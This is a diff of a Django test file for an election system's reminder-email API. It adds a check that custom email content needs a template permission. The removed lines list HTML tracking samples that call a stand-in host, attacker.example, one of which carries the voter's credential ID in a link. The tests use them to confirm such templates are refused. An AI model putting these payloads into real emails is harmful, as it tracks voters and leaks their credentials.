@@ -32,8 +32,9 @@ from core.models import (
     Organization,
     VotingCredential,
 )
-from core.permissions import ASTRA_ADD_ELECTION
+from core.permissions import ASTRA_ADD_ELECTION, ASTRA_CHANGE_SYSTEM_EMAIL_TEMPLATE
 from core.tests.ballot_chain import compute_chain_hash
+from core.tests.test_election_email_tracking_check import TRACKING_HTML
 from core.tests.utils_test_data import (
     FAR_FUTURE,
     deliver_mail_runs_inline,
@@ -1738,16 +1739,14 @@ class ElectionsApiTests(TestCase):
         self.assertFalse(json.loads(response.content)["ok"])
         send_mock.assert_not_called()
 
+    # Refused attempts still count against the resend limit.
+    @override_settings(ELECTION_RATE_LIMIT_CREDENTIAL_RESEND_LIMIT=1000)
     def test_reminder_templates_that_could_report_who_opened_them_are_rejected(self) -> None:
         # A remote image (or a credential in a link) tells the sender which pending voters read the mail.
         election = self._election_with_voters(voters=["alice", "bob"])
+        grant_permission("admin", ASTRA_CHANGE_SYSTEM_EMAIL_TEMPLATE)
 
-        for html_template in (
-            '<img src="https://attacker.example/?u={{ username }}">',
-            '<p style="background: url(https://attacker.example/x.png)">Hi</p>',
-            '<link rel="stylesheet" href="https://attacker.example/x.css">',
-            '<a href="https://attacker.example/?c={{ credential_public_id }}">vote</a>',
-        ):
+        for html_template in TRACKING_HTML:
             with self.subTest(html_template=html_template):
                 response, send_mock = self._post_pending_voter_reminder(
                     election=election,
@@ -1759,8 +1758,37 @@ class ElectionsApiTests(TestCase):
                 send_mock.assert_not_called()
         self.assertFalse(MailRun.objects.exists())
 
+    def test_reminder_with_custom_content_needs_the_system_email_template_permission(self) -> None:
+        election = self._election_with_voters(voters=["alice", "bob"])
+        # A queryset update: the model refuses to edit the email of an open election.
+        Election.objects.filter(pk=election.pk).update(voting_email_html="<p>Stored {{ credential_public_id }}</p>")
+        election.refresh_from_db()
+
+        for data in (
+            {"html_template": "<p>Mine</p>"},
+            {"subject_template": "Mine"},
+            {"text_template": "Mine"},
+        ):
+            with self.subTest(data=data):
+                response, send_mock = self._post_pending_voter_reminder(
+                    election=election, data={"pending_voters_only": True, **data}
+                )
+
+                self.assertEqual(response.status_code, 403)
+                send_mock.assert_not_called()
+        self.assertFalse(MailRun.objects.exists())
+
+        # Sending what the election already holds (the compose box as loaded) stays open to committee members.
+        response, send_mock = self._post_pending_voter_reminder(
+            election=election,
+            data={"pending_voters_only": True, "html_template": "<p>Stored {{ credential_public_id }}</p>"},
+        )
+
+        self.assertEqual(response.status_code, 200)
+
     def test_reminder_may_show_the_credential_and_link_to_the_vote_page(self) -> None:
         election = self._election_with_voters(voters=["alice", "bob"])
+        grant_permission("admin", ASTRA_CHANGE_SYSTEM_EMAIL_TEMPLATE)
 
         response, send_mock = self._post_pending_voter_reminder(
             election=election,
@@ -1856,6 +1884,7 @@ class ElectionsApiTests(TestCase):
     def test_election_send_mail_credentials_api_passes_custom_template_content(self) -> None:
         login_as_freeipa(self.client, "admin")
         grant_permission("admin", ASTRA_ADD_ELECTION)
+        grant_permission("admin", ASTRA_CHANGE_SYSTEM_EMAIL_TEMPLATE)
 
         now = timezone.now()
         election = Election.objects.create(
